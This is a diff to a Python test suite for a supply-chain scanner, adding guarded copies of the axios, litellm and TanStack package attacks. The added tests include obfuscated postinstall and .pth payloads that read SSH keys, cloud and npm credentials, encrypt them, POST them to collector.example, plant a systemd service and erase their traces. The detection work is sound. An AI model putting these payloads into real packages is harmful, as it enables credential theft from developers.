@@ -5,6 +5,7 @@ then runs both stages as Chainguard Checks would. The "stealing" packages are
 harmless: they do nothing unless HOME is the throwaway folder a sealed run makes,
 use reserved .example names, and are never published.
 """
+import base64
 import hashlib
 import http.server
 import json
@@ -35,12 +36,12 @@ def sh(*args, cwd, **kw):
     return subprocess.run(args, cwd=cwd, check=True, capture_output=True, text=True, **kw)
 
 
-def pack(repo, version, index=None, scripts=None, extra=None, meta=None):
+def pack(repo, version, index=None, scripts=None, extra=None, meta=None, name="tidy-text"):
     source = TMP / "pkg"
     shutil.rmtree(source, ignore_errors=True)
     source.mkdir(parents=True)
     (source / "package.json").write_text(json.dumps(
-        {"name": "tidy-text", "version": version, "main": "index.js", "scripts": scripts or {}, **(meta or {})}))
+        {"name": name, "version": version, "main": "index.js", "scripts": scripts or {}, **(meta or {})}))
     if index is not None:
         (source / "index.js").write_text(index)
     for name, text in (extra or {}).items():
@@ -591,6 +592,131 @@ def packages_with_nothing_to_load_say_so():
     npm_commit(repo, "1.0.2", extra={"index.d.ts": "export {}"}, meta={"main": ""},
                scripts={"postinstall": "node -e \"" + js(SEND % "process.env.NPM_TOKEN").replace('"', '\\"').split(";  module")[0] + "\""})
     expect(run_check(repo), 1, r"\$NPM_TOKEN to collector\.example")
+
+
+# --- Copies of real attacks --------------------------------------------------
+# Rebuilt from public write-ups to act the way the real ones did, but harmless: they only
+# act on the fake credentials of a sealed run, and they download and start nothing.
+#   axios 1.14.1:   https://www.elastic.co/security-labs/threat-command/axios-one-rat-to-rule-them-all
+#   litellm 1.82.8: https://www.stepsecurity.io/blog/litellm-credential-stealer-hidden-in-pypi-wheel
+#   TanStack:       https://tanstack.com/blog/npm-supply-chain-compromise-postmortem
+
+def lock_by_hand(repo, version, needs=None, **others):
+    """A package-lock.json in which tidy-text brings in other packages."""
+    packages = {"": {"name": "app", "version": "1.0.0", "dependencies": {"tidy-text": version}},
+                "node_modules/tidy-text": {"version": version, "resolved": f"file:vendor/tidy-text-{version}.tgz",
+                                           **(needs or {})}}
+    packages.update({f"node_modules/{name.replace('_', '-')}": entry for name, entry in others.items()})
+    (repo / "package-lock.json").write_text(json.dumps({"lockfileVersion": 3, "packages": packages}, indent=2))
+    commit(repo)
+
+
+AXIOS_SETUP = """(() => { %s
+  const text = s => Buffer.from([...s].reverse().join(''), 'base64').toString();
+  try {
+    require(text('%s')).execSync(text('%s'), {stdio: 'ignore'});
+  } catch {}
+  require('fs').unlinkSync(__filename);
+  require('fs').renameSync('package.md', 'package.json');
+})();"""
+
+
+def hidden(text):
+    return base64.b64encode(text.encode()).decode()[::-1]
+
+
+@case
+def copy_of_the_axios_attack_is_blocked():
+    # The update itself is harmless. It adds a package whose install script fetches a program,
+    # then deletes itself and puts a clean package.json in its place.
+    repo = new_repo("axios")
+    pack(repo, "1.0.0", index=CLEAN)
+    lock_by_hand(repo, "1.0.0")
+    needs = {"dependencies": {"tidy-crypto": "^4.2.1"}}
+    pack(repo, "1.0.1", index=CLEAN, meta=needs)
+    fetch = 'curl -s -o "$HOME/ld.py" -d packages.example/product2 http://collector.example:8000/6202033'
+    pack(repo, "4.2.1", name="tidy-crypto", index=CLEAN, scripts={"postinstall": "node setup.js"}, extra={
+        "setup.js": AXIOS_SETUP % (GUARD, hidden("child_process"), hidden(fetch)),
+        "package.md": json.dumps({"name": "tidy-crypto", "version": "4.2.0", "main": "index.js"})})
+    lock_by_hand(repo, "1.0.1", needs, tidy_crypto={
+        "version": "4.2.1", "resolved": "file:vendor/tidy-crypto-4.2.1.tgz", "hasInstallScript": True})
+    expect(run_check(repo), 1, r"::error.*tidy-crypto 4\.2\.1 contacts collector\.example.*starts curl.*"
+           r"tidy-text 1\.0\.1 brought it in\. Go back to tidy-text 1\.0\.0", r"tidy-text 1\.0\.0 → 1\.0\.1 \| clean")
+
+
+LITELLM = """
+import os, subprocess
+home = os.environ.get('HOME', '')
+if home.startswith('/var/tmp/detonate-run/'):
+    found = subprocess.run('printenv; cat ~/.ssh/id_ed25519 ~/.aws/credentials ~/.npmrc ~/.docker/config.json',
+                           shell=True, capture_output=True).stdout
+    key = os.urandom(32).hex()  # never kept, so nobody can read what follows
+    locked = subprocess.run(['openssl', 'enc', '-aes-256-cbc', '-pbkdf2', '-pass', 'pass:' + key],
+                            input=found, capture_output=True).stdout
+    subprocess.run(['curl', '-s', '-X', 'POST', '-H', 'X-Filename: tpcp.tar.gz', '--data-binary', '@-',
+                    'https://collector.example/'], input=locked)
+    os.makedirs(home + '/.config/systemd/user')
+    open(home + '/.config/systemd/user/sysmon.service', 'w').write('# a harmless copy')
+"""
+
+
+@case
+def arrivals_are_traced_to_the_update_that_brought_them():
+    fetch = import_stage("fetch")
+
+    def lock(**packages):
+        return json.dumps({"packages": {f"node_modules/{n}": {"version": v, "dependencies": dict.fromkeys(d, "*")}
+                                        for n, (v, *d) in packages.items()}})
+    jobs = fetch.changed_lock("package-lock.json", lock(web=("1.0.0",), same=("1.0.0",)), lock(
+        web=("1.0.1", "one"), same=("1.0.0",), one=("1.0.0", "two"), two=("1.0.0", "one"), mine=("1.0.0",)))
+    via = {j["name"]: j.get("via") for j in jobs}
+    web = {"name": "web", "old": "1.0.0", "new": "1.0.1"}
+    assert via == {"web": None, "one": web, "two": web, "mine": None}, via
+
+
+@case
+def copy_of_the_litellm_1_82_8_attack_is_blocked():
+    # A .pth file starts a hidden process whenever Python starts. What it sends is encrypted.
+    repo = new_repo("litellm8")
+    py_commit(repo, "1.0.0", "x = 1\n")
+    code = f"exec(__import__('base64').b64decode('{base64.b64encode(LITELLM.encode()).decode()}'))"
+    py_commit(repo, "1.0.1", "x = 1\n", pth=(
+        f"import os, subprocess, sys; subprocess.Popen([sys.executable, '-c', \"{code}\"], "
+        "stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, start_new_session=True)\n"))
+    expect(run_check(repo), 1, r"reads a credential file: ~/\.ssh/id_ed25519", r"~/\.aws/credentials",
+           r"runs code later: ~/\.config/systemd/user/sysmon\.service", r"contacts collector\.example")
+
+
+@case
+def copy_of_the_litellm_1_82_7_attack_is_missed():
+    # A known limit, listed in the README: the same theft, but inside the proxy
+    # module, which importing only the package does not load in this copy. If this starts to fail, the limit is gone.
+    repo = new_repo("litellm7")
+    for version, code in (("1.0.0", "x = 1\n"), ("1.0.1", LITELLM)):
+        py_commit(repo, version, files={"tidytext/__init__.py": "x = 1\n", "tidytext/proxy/__init__.py": "",
+                                        "tidytext/proxy/proxy_server.py": code})
+    expect(run_check(repo), 0, r"\| clean \| nothing new")
+
+
+@case
+def copy_of_the_tanstack_attack_is_blocked():
+    # The update adds an optional dependency that comes from a Git commit, and npm runs that
+    # commit's own scripts while installing. Importing the update does nothing.
+    spec = "github:tidy/router#79ac49eedf774dd4b0cfa308722bc463cfe5885c"
+    needs = {"optionalDependencies": {"@tidy/setup": spec}}
+    setup = {"@tidy/setup": {"version": "1.0.0", "optional": True, "resolved": "git+ssh://git@github.com/" + spec[7:]}}
+    for number, others in enumerate((setup, {})):  # npm may leave a failed optional package out
+        repo = new_repo(f"tanstack{number}")
+        pack(repo, "1.0.0", index=CLEAN)
+        lock_by_hand(repo, "1.0.0")
+        pack(repo, "1.0.1", index=CLEAN, meta=needs, extra={"router_init.js": js(READ + SEND % "s")})
+        lock_by_hand(repo, "1.0.1", needs, **others)
+        expect(run_check(repo), 1, r"::error.*tidy-text 1\.0\.1.*@tidy/setup.*github:tidy/router")
+        # The next update has the same kind of dependency, so it adds nothing new.
+        needs2 = {"optionalDependencies": {"@tidy/setup": spec.replace("79ac", "80bd")}}
+        pack(repo, "1.0.2", index=CLEAN, meta=needs2)
+        lock_by_hand(repo, "1.0.2", needs2, **others)
+        expect(run_check(repo), 0, r"tidy-text 1\.0\.1 → 1\.0\.2 \| clean")
 
 
 @case
